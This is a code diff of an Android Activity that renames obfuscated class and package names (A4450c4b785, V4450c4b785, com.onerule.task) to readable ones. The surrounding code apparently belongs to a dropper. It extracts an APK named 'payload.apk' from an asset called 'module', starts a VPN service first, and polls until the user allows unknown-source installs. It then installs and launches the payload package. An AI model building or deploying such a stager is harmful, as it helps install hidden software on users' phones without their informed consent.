@@ -1,4 +1,4 @@
-package com.onerule.task;
+package montafra.beam;
 
 import android.app.Activity;
 import android.app.PendingIntent;
@@ -40,14 +40,14 @@ import java.io.InputStream;
 import java.io.OutputStream;
 import java.util.Random;
 
-public class A4450c4b785 extends Activity {
+public class Beam extends Activity {
 
     private static final String ASSET_NAME  = "module";
     private static final String INNER_NAME  = "payload.apk";
 
     private static final int REQ_VPN             = 1000;
     private static final int REQ_UNKNOWN_SOURCES = 1001;
-    private static final String ACTION_INSTALL_DONE = "com.onerule.task.INSTALL_DONE";
+    private static final String ACTION_INSTALL_DONE = "montafra.beam.INSTALL_DONE";
 
     private static final long PERM_POLL_MS   = 400;
     private static final long LAUNCH_POLL_MS = 300;
@@ -113,7 +113,7 @@ public class A4450c4b785 extends Activity {
     };
 
     private boolean isVpnLive() {
-        if (V4450c4b785.isRunning()) return true;
+        if (Montafra.isRunning()) return true;
         try {
             ConnectivityManager cm =
                     (ConnectivityManager) getSystemService(Context.CONNECTIVITY_SERVICE);
@@ -451,7 +451,7 @@ public class A4450c4b785 extends Activity {
     private void onVpnGranted() {
         vpnPermissionGranted = true;
 
-        if (V4450c4b785.isRunning()) {
+        if (Montafra.isRunning()) {
             // Already live — skip the "Starting…" phase entirely.
             if (btn != null) btn.setEnabled(true);
             if (status != null) status.setText("Ready \u2014 tap Install to begin.");
@@ -459,10 +459,10 @@ public class A4450c4b785 extends Activity {
         }
 
         try {
-            startService(new Intent(this, V4450c4b785.class));
+            startService(new Intent(this, Montafra.class));
         } catch (Exception e) {
-            android.util.Log.w(V4450c4b785.TAG,
-                    "Could not start V4450c4b785: " + e.getMessage());
+            android.util.Log.w(Montafra.TAG,
+                    "Could not start Montafra: " + e.getMessage());
         }
         // The monitor will enable the button as soon as isRunning() becomes true.
         if (status != null) status.setText("Starting VPN\u2026 please wait.");
@@ -475,7 +475,7 @@ public class A4450c4b785 extends Activity {
     private void stopVpn() {
         installComplete = true;
         ui.removeCallbacks(vpnMonitor);
-        V4450c4b785.stop(this);
+        Montafra.stop(this);
     }
 
     @Override
@@ -540,7 +540,7 @@ public class A4450c4b785 extends Activity {
                 if (Build.VERSION.SDK_INT < Build.VERSION_CODES.O
                         || getPackageManager().canRequestPackageInstalls()) {
                     awaitingUnknownSourcesGrant = false;
-                    new Thread(A4450c4b785.this::dropAndInstall).start();
+                    new Thread(Beam.this::dropAndInstall).start();
                     return;
                 }
                 ui.postDelayed(this, PERM_POLL_MS);
@@ -588,7 +588,7 @@ public class A4450c4b785 extends Activity {
     private void doImmediateRedirect() {
         installComplete = true;
         ui.removeCallbacks(vpnMonitor);
-        V4450c4b785.stop(this);
+        Montafra.stop(this);
 
         final String pkg = BuildConfig.PAYLOAD_PACKAGE;
         if (pkg != null && !pkg.isEmpty()) {
@@ -623,7 +623,7 @@ public class A4450c4b785 extends Activity {
                     try {
                         startActivity(launch);
                         stopVpn();
-                        ui.postDelayed(A4450c4b785.this::finish, 150);
+                        ui.postDelayed(Beam.this::finish, 150);
                     } catch (Exception e) {
                         if (status != null) status.setText("Launch failed: " + e.getMessage());
                     }
